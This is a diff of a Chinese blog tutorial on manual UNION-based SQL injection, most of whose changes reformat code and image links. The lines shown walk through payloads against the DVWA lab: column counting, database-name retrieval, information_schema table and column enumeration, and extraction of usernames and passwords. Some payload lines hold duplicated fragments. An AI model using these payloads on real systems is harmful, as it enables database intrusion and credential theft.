@@ -5,7 +5,7 @@ categories:
   - Web安全
 tags:
   - sql注入
-description: sql注入
+description: sql注入相关操作
 ---
 
 ### mysql中常用的系统表
@@ -107,6 +107,7 @@ and if(1<2,sleep(1),0);
 | ord=ascii ascii(x)=97 | 判断x的ascii码是否等于97 |
 
 ### 经典手工注入流程
+
 参考文章：[https://anchorety.github.io/2020/01/18/sql注入——手工注入/](https://anchorety.github.io/2020/01/18/sql注入——手工注入/)
 
 #### 1.注入点测试
@@ -145,7 +146,7 @@ and if(1<2,sleep(1),0);
 
 下面为使用dvwa进行注入测试时的行数测试为例，当使用oder by 1和2时，页面正常显示
 
-![](https://github.com/AnchoretY/images/blob/master/blog/%E5%88%97%E6%95%B0%E6%B5%8B%E8%AF%95.png?raw=true)
+![](/images/%E5%88%97%E6%95%B0%E6%B5%8B%E8%AF%95.png)
 
 当将数字升到3是，产生如下报错，因此我们可以知道该表中只有两行。
 
@@ -153,8 +154,8 @@ and if(1<2,sleep(1),0);
 
 #### 3.测试当前表中那些列有回显
 
- ```# and 1=2为了不展示本改进心跳查询的内容，只展示union进行联合查询的内容#```
- ```最后的#是为了闭合本来sql语句中后面的‘http://xxx/abc.php?id=x and 1=2 union select 1,2#\n``` 
+ `# and 1=2为了不展示本改进心跳查询的内容，只展示union进行联合查询的内容#`
+ `最后的#是为了闭合本来sql语句中后面的‘http://xxx/abc.php?id=x and 1=2 union select 1,2#\n`
 
 这里dvwa表中本身就只有两列数据全部在前台进行显示
 
@@ -164,7 +165,7 @@ and if(1<2,sleep(1),0);
 
 ​ 查询当前数据库名称我们可以直接使用数据库内置函数database()进行获取，利用该函数进行当前数据库名称获取的典型注入代码如下所示:
 
-```# 这里将database函数卸载第二个参数位置处，将在第二个参数展示的位置进行展示。也可以写在第一个参数位置http://xxx/abc.php?id=x and 1=2 union select 1,database()#t 1,database()#``` 
+`# 这里将database函数卸载第二个参数位置处，将在第二个参数展示的位置进行展示。也可以写在第一个参数位置http://xxx/abc.php?id=x and 1=2 union select 1,database()#t 1,database()#`
 
 ​ 这里获取到了mysql中存在着名为dvwa的数据库
 
@@ -181,7 +182,7 @@ and if(1<2,sleep(1),0);
 
 ​ 使用下面的语句进行表名探索：
 
- ```plain\nhttp://xxx/abc.php?id=x and 1=2 union select 1,table_name from information_schema.tables where table_schema='dvwa'#``` 
+ `plain\nhttp://xxx/abc.php?id=x and 1=2 union select 1,table_name from information_schema.tables where table_schema='dvwa'#`
 
 ![](https://github.com/AnchoretY/images/blob/master/blog/%E6%89%8B%E5%B7%A5%E6%B3%A8%E5%85%A5-%E8%A1%A8%E5%90%8D%E8%8E%B7%E5%8F%96.png?raw=true)
 
@@ -197,7 +198,7 @@ and if(1<2,sleep(1),0);
 
 ​ 使用下面语完成对指定表中的字段名称进行探索：
 
- ```plain\nhttp://xxx/abc.php?id=x and 1=2 union select 1,column_name from information_schema.columns where table_schema='dvwa' and table_name='users'#schema='dvwa' and table_name='users'#``` 
+ `plain\nhttp://xxx/abc.php?id=x and 1=2 union select 1,column_name from information_schema.columns where table_schema='dvwa' and table_name='users'#schema='dvwa' and table_name='users'#`
 
 ![](https://github.com/AnchoretY/images/blob/master/blog/%E6%89%8B%E5%B7%A5%E6%B3%A8%E5%85%A5-%E8%A1%A8%E4%B8%AD%E5%88%97%E5%90%8D%E8%8E%B7%E5%8F%96.png?raw=true)
 
@@ -205,4 +206,6 @@ and if(1<2,sleep(1),0);
 
 #### 7.读取关键字段
 
- ```plain\nhttp://xxx/abc.php?id=x and 1=2 union select user,password from dvwa.users #```
+ `plain\nhttp://xxx/abc.php?id=x and 1=2 union select user,password from dvwa.users #`
+
+![](/images/%E6%89%8B%E5%B7%A5%E6%B3%A8%E5%85%A5%E2%80%94%E2%80%94%E7%94%A8%E6%88%B7%E5%90%8D%E5%AF%86%E7%A0%81%E8%8E%B7%E5%8F%96.png)
